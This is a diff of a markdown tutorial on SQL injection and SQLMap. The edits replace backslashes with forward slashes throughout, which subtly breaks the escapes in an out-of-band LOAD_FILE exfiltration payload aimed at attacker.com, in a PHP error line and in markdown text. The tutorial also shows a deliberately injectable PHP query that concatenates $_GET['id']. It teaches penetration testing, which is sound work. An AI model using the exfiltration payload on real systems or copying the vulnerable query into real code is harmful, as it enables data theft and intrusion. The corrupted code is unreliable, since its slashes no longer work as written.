@@ -1,4 +1,4 @@
----
+﻿---
 icon: database
 ---
 
@@ -197,7 +197,7 @@ Example of `Out-of-band SQL Injection`:
 Code: sql
 
 ```sql
-LOAD_FILE(CONCAT('\\\\',@@version,'.attacker.com\\README.txt'))
+LOAD_FILE(CONCAT('////',@@version,'.attacker.com//README.txt'))
 ```
 
 This is considered one of the most advanced types of SQLi, used in cases where all other types are either unsupported by the vulnerable web application or are too slow (e.g., time-based blind SQLi). SQLMap supports out-of-band SQLi through "DNS exfiltration," where requested queries are retrieved through DNS traffic.
@@ -301,7 +301,7 @@ $link = mysqli_connect($host, $username, $password, $database, 3306);
 $sql = "SELECT * FROM users WHERE id = " . $_GET["id"] . " LIMIT 0, 1";
 $result = mysqli_query($link, $sql);
 if (!$result)
-    die("<b>SQL error:</b> ". mysqli_error($link) . "<br>\n");
+    die("<b>SQL error:</b> ". mysqli_error($link) . "<br>/n");
 ```
 
 As error reporting is enabled for the vulnerable SQL query, there will be a database error returned as part of the web-server response in case of any SQL query execution problems. Such cases ease the process of SQLi detection, especially in case of manual parameter value tampering, as the resulting errors are easily recognized:
@@ -421,7 +421,7 @@ While it is not its primary purpose, SQLMap also runs a quick heuristic test for
 
 `Log Message:`
 
-* "it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? \[Y/n]"
+* "it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? /[Y/n]"
 
 In a normal run, SQLMap tests for all supported DBMSes. In case that there is a clear indication that the target is using the specific DBMS, we can narrow down the payloads to just that specific DBMS.
 
@@ -429,9 +429,9 @@ In a normal run, SQLMap tests for all supported DBMSes. In case that there is a 
 
 `Log Message:`
 
-* "for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (1) and risk (1) values? \[Y/n]"
+* "for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (1) and risk (1) values? /[Y/n]"
 
-If there is a clear indication that the target uses the specific DBMS, it is also possible to extend the tests for that same specific DBMS beyond the regular tests.\
+If there is a clear indication that the target uses the specific DBMS, it is also possible to extend the tests for that same specific DBMS beyond the regular tests./
 This basically means running all SQL injection payloads for that specific DBMS, while if no DBMS were detected, only top payloads would be tested.
 
 **Reflective values found**
@@ -482,7 +482,7 @@ Note that this depends on the affected table in the vulnerable query.
 
 `Log Message:`
 
-* "GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? \[y/N]"
+* "GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? /[y/N]"
 
 This is one of the most important messages of SQLMap, as it means that the parameter was found to be vulnerable to SQL injections. In the regular cases, the user may only want to find at least one injection point (i.e., parameter) usable against the target. However, if we were running an extensive test on the web application and want to report all potential vulnerabilities, we can continue searching for all vulnerable parameters.
 
